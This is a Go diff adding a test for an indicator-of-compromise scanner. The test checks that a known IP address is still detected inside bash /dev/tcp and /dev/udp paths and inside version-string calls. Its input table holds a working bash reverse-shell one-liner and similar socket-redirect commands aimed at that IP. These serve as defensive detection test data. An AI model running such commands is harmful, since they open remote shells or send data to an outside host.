@@ -118,3 +118,24 @@ func TestScanWithPreloadedSet(t *testing.T) {
 		t.Errorf("preloaded-set scan should not warn: %+v", rep.Warnings)
 	}
 }
+
+// A known address is found in bash's network paths, and a call that names a version does not hide it.
+func TestMatchTextFindsAddressInShellPathAndVersionCall(t *testing.T) {
+	const bad = "45.61.136.85"
+	set := NewIndicatorSet()
+	set.Add(&Indicator{Type: TypeIPv4, Value: bad})
+	for line, want := range map[string]bool{
+		"bash -i >& /dev/tcp/" + bad + "/443 0>&1":   true,
+		"exec 5<>/dev/tcp/" + bad + "/443":           true,
+		"cat x > /dev/udp/" + bad + "/53":            true,
+		`new Version("` + bad + `")`:                 true,
+		`[assembly: AssemblyVersion("` + bad + `")]`: true,
+		"User-Agent: Tool/" + bad:                    false,
+		"/usr/lib/tcp/" + bad + "/bin":               false,
+		`version = "` + bad + `"`:                    false,
+	} {
+		if got := len(NewMatcher(set, 0).MatchText("a.txt", line)) > 0; got != want {
+			t.Errorf("found: %v, want %v: %s", got, want, line)
+		}
+	}
+}
